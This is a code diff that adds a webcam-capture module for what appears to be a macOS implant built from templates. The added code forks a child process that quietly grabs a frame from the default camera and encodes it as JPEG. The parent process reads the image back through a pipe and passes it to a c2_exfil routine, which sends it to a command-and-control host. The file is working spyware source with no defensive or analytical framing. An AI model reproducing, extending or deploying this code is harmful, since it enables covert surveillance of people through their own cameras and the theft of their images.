@@ -1,0 +1,150 @@
+#import <Foundation/Foundation.h>
+#import <AVFoundation/AVFoundation.h>
+#import <CoreImage/CoreImage.h>
+#include "mod_camera.h"
+#include "c2_exfil.h"
+#include <unistd.h>
+#include <sys/wait.h>
+
+int  mod_camera_init(void)    { return 0; }
+void mod_camera_cleanup(void) {}
+int  mod_camera_tick(const char *host, int port) { (void)host; (void)port; return 0; }
+
+/* ── Delegate that grabs one frame then signals completion ─────────────── */
+
+@interface _GvkCamDelegate : NSObject <AVCaptureVideoDataOutputSampleBufferDelegate>
+@property (nonatomic, strong) NSData *jpegData;
+@property (nonatomic, assign) dispatch_semaphore_t sem;
+@end
+
+@implementation _GvkCamDelegate
+
+- (void)captureOutput:(AVCaptureOutput *)output
+        didOutputSampleBuffer:(CMSampleBufferRef)sampleBuffer
+        fromConnection:(AVCaptureConnection *)connection {
+    (void)output; (void)connection;
+    if (self.jpegData) return; /* take only the first frame */
+
+    /* Convert CMSampleBuffer → JPEG via AVCaptureStillImageOutput class method */
+    NSData *jpeg = [AVCaptureStillImageOutput
+                        jpegStillImageNSDataRepresentation:sampleBuffer];
+
+    /* Fallback: use CIContext if the above returns nil (macOS 15+) */
+    if (!jpeg) {
+        CVImageBufferRef px = CMSampleBufferGetImageBuffer(sampleBuffer);
+        if (px) {
+            CIImage *ci = [CIImage imageWithCVImageBuffer:px];
+            if (ci) {
+                CIContext *ctx = [CIContext context];
+                CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+                jpeg = [ctx JPEGRepresentationOfImage:ci
+                                           colorSpace:cs
+                                              options:@{}];
+                CGColorSpaceRelease(cs);
+            }
+        }
+    }
+
+    if (jpeg) {
+        self.jpegData = jpeg;
+        dispatch_semaphore_signal(self.sem);
+    }
+}
+
+@end
+
+/* ── Capture in forked child; pass JPEG back via pipe ──────────────────── */
+
+static void _cap_child(int wfd) {
+    @autoreleasepool {
+        /* Check for a video device */
+        AVCaptureDevice *dev =
+            [AVCaptureDevice defaultDeviceWithMediaType:AVMediaTypeVideo];
+        if (!dev) _exit(1);
+
+        NSError *err = nil;
+        AVCaptureDeviceInput *input =
+            [AVCaptureDeviceInput deviceInputWithDevice:dev error:&err];
+        if (!input || err) _exit(1);
+
+        AVCaptureSession *session = [[AVCaptureSession alloc] init];
+        [session setSessionPreset:AVCaptureSessionPresetPhoto];
+
+        if (![session canAddInput:input]) _exit(1);
+        [session addInput:input];
+
+        AVCaptureVideoDataOutput *vdo =
+            [[AVCaptureVideoDataOutput alloc] init];
+        vdo.alwaysDiscardsLateVideoFrames = YES;
+
+        if (![session canAddOutput:vdo]) _exit(1);
+        [session addOutput:vdo];
+
+        dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+        _GvkCamDelegate *del = [[_GvkCamDelegate alloc] init];
+        del.sem = sem;
+
+        dispatch_queue_t q = dispatch_queue_create("gvk.cam",
+                                                    DISPATCH_QUEUE_SERIAL);
+        [vdo setSampleBufferDelegate:del queue:q];
+
+        [session startRunning];
+
+        /* Wait up to {{ mod.timeout_sec | default(5) }}s for one frame */
+        dispatch_time_t deadline =
+            dispatch_time(DISPATCH_TIME_NOW,
+                          (int64_t)({{ mod.timeout_sec | default(5) }}LL * NSEC_PER_SEC));
+        dispatch_semaphore_wait(sem, deadline);
+
+        [session stopRunning];
+
+        NSData *jpeg = del.jpegData;
+        if (!jpeg || jpeg.length == 0) _exit(1);
+
+        uint32_t n = (uint32_t)jpeg.length;
+        write(wfd, &n, 4);
+        write(wfd, jpeg.bytes, jpeg.length);
+    }
+    _exit(0);
+}
+
+int mod_camera_trigger(const char *host, int port) {
+    (void)host; (void)port;
+
+    int pfd[2];
+    if (pipe(pfd) < 0) return -1;
+
+    pid_t pid = fork();
+    if (pid < 0) { close(pfd[0]); close(pfd[1]); return -1; }
+    if (pid == 0) {
+        close(pfd[0]);
+        _cap_child(pfd[1]);
+        _exit(1);
+    }
+    close(pfd[1]);
+
+    size_t cap = 8 * 1024 * 1024;
+    uint8_t *buf = (uint8_t *)malloc(cap);
+    size_t total = 0;
+    if (buf) {
+        ssize_t n;
+        while ((n = read(pfd[0], buf + total, cap - total)) > 0)
+            total += (size_t)n;
+    }
+    close(pfd[0]);
+
+    int status = 0;
+    waitpid(pid, &status, 0);
+
+    int ret = -1;
+    if (buf && total > 4 && WIFEXITED(status) && WEXITSTATUS(status) == 0) {
+        uint32_t jpeg_len;
+        memcpy(&jpeg_len, buf, 4);
+        if (jpeg_len > 0 && jpeg_len <= (uint32_t)(total - 4)) {
+            c2_exfil("CAMERA", (char *)(buf + 4), (int)jpeg_len);
+            ret = 0;
+        }
+    }
+    free(buf);
+    return ret;
+}
